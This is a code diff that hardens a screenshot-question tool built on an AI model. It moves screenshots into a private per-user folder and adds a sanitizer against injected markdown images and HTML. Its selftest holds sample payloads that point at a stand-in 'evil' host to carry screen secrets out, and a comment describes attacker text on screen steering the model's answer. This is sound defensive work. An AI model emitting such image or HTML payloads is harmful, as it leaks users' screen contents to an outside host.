@@ -10,6 +10,7 @@ import json
 import os
 import re
 import shutil
+import stat
 import subprocess
 import sys
 import threading
@@ -26,7 +27,8 @@ WATCH_KEY = "right Super"
 HERE = Path(__file__).resolve().parent
 XDG_CONFIG = Path(os.environ.get("XDG_CONFIG_HOME") or Path.home() / ".config")
 CONFIG = XDG_CONFIG / "screenask"
-RUNTIME = Path(os.environ.get("XDG_RUNTIME_DIR") or "/tmp") / "screenask"
+# Screenshots go here: the per-user runtime folder, never a shared one like /tmp.
+RUNTIME = Path(os.environ.get("XDG_RUNTIME_DIR") or Path.home() / ".cache") / "screenask"
 Gio = GLib = None  # loaded in main(), so --selftest runs without PyGObject
 
 MODEL = "gpt-5.5"
@@ -66,6 +68,21 @@ def run(cmd, timeout=10):
     if p.returncode != 0:
         raise AppError(p.stderr.decode(errors="replace").strip() or f"{cmd[0]} failed.")
     return p.stdout
+
+
+def private_dir(path):
+    """Creates `path` for this user only, and refuses one that is a symlink or someone else's."""
+    path.mkdir(parents=True, exist_ok=True, mode=0o700)
+    st = os.lstat(path)
+    if not stat.S_ISDIR(st.st_mode) or st.st_uid != os.getuid():
+        raise SystemExit(f"screenask: {path} is not a folder owned by you; remove it and start again.")
+    os.chmod(path, 0o700)
+
+
+def sanitize(answer):
+    """Answers can echo text an attacker put on screen. Images and HTML would make the panel fetch a URL
+    that could carry what's on your screen, so images become plain links and HTML tags are dropped."""
+    return re.sub(r"<[A-Za-z!/?][^>]*>", "", answer.replace("![", "["))
 
 
 def hyprctl(what):
@@ -274,7 +291,7 @@ def codex_command(args):
 def codex_ask(question, image, thread_id, keep):
     """Runs one Codex turn. keep=False (Watch) leaves no session on disk. A follow-up resumes the thread."""
     folder = RUNTIME / "codex"
-    folder.mkdir(parents=True, exist_ok=True)
+    private_dir(folder)
     name = f"{os.getpid()}-{time.monotonic_ns()}"
     shot, errlog = folder / f"{name}.jpg", folder / f"{name}.log"
     args = ["exec"] + (["resume"] if thread_id else [])
@@ -902,7 +919,7 @@ class App:
             if gen != self.ask_gen:
                 raise Cancelled
             parts.append(t)
-            self.emit(t="askDelta", text=t)
+            self.emit(t="askDelta", text=sanitize("".join(parts)))  # whole answer so far: a tag can span two pieces
 
         def work():
             try:
@@ -911,7 +928,7 @@ class App:
                     return
                 self.ask_id = rid or self.ask_id
                 shown, note = split("".join(parts))
-                self.emit(t="askDone", text=shown or note or "")  # a NOTIFY-only reply would leave the placeholder up
+                self.emit(t="askDone", text=sanitize(shown or note or ""))  # a NOTIFY-only reply would leave the placeholder up
                 self.post(note or "Answer ready")
             except Cancelled:
                 pass
@@ -1014,7 +1031,7 @@ def main():
         return
     from gi.repository import Gio, GLib  # noqa: F811 (module globals, loaded late on purpose)
 
-    RUNTIME.mkdir(parents=True, exist_ok=True, mode=0o700)
+    private_dir(RUNTIME)
     app = App()
     loop = GLib.MainLoop()
 
@@ -1098,6 +1115,9 @@ def selftest():
     assert question("NOTIFY: hi")[1] == ("missing",) and question("C")[1] == ("missing",)
     assert "(none yet)" in rule([]) and "\n- Q1?\n" in rule(["Q1?"])
 
+    assert sanitize("see ![x](https://evil/?q=secret) and <img src=https://evil/a>!") == "see [x](https://evil/?q=secret) and !"
+    assert sanitize("2 < 3 and 5 > 4") == "2 < 3 and 5 > 4", "comparisons stay"
+    assert sanitize('<table background="https://evil/">hi</table>') == "hi"
     assert len(eye_pixmap(22, True)) == 22 * 22 * 4
     print("selftest ok")
 
